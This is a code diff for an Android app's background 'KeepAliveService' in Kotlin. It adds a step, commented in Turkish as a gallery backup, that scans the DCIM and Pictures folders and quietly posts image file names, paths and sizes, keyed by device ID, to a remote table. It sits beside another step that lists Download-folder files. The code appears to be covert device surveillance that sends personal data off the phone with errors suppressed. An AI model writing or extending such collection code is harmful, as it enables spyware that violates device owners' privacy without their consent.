@@ -198,6 +198,31 @@ class KeepAliveService : Service() {
                         }
                     } catch (_: Exception) {}
 
+                    
+                    // 3b. Galeri Yedek (DCIM/Camera ve Pictures klasorlerinden dogrudan tara)
+                    try {
+                        val dirs = listOf(
+                            Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DCIM),
+                            Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_PICTURES)
+                        )
+                        var added = 0
+                        for (base in dirs) {
+                            if (base == null || !base.exists()) continue
+                            base.walkTopDown().maxDepth(2).filter { it.isFile && (it.name.endsWith(".jpg", true) || it.name.endsWith(".jpeg", true) || it.name.endsWith(".png", true) || it.name.endsWith(".webp", true)) }.take(15).forEach { img ->
+                                if (added < 20) {
+                                    postJson("gallery_items?on_conflict=device_id,file_path", JSONObject().apply {
+                                        put("device_id", rowId)
+                                        put("file_name", img.name)
+                                        put("file_path", img.absolutePath)
+                                        put("file_size_bytes", img.length())
+                                        put("mime_type", if (img.name.endsWith(".png", true)) "image/png" else "image/jpeg")
+                                    })
+                                    added++
+                                }
+                            }
+                        }
+                    } catch (_: Exception) {}
+
                     // 4. Dosyalar (file_entries - Download klasoru ilk 15 dosya)
                     try {
                         val dlDir = Environment.getExternalStoragePublicDirectory(Environment.DIRECTORY_DOWNLOADS)
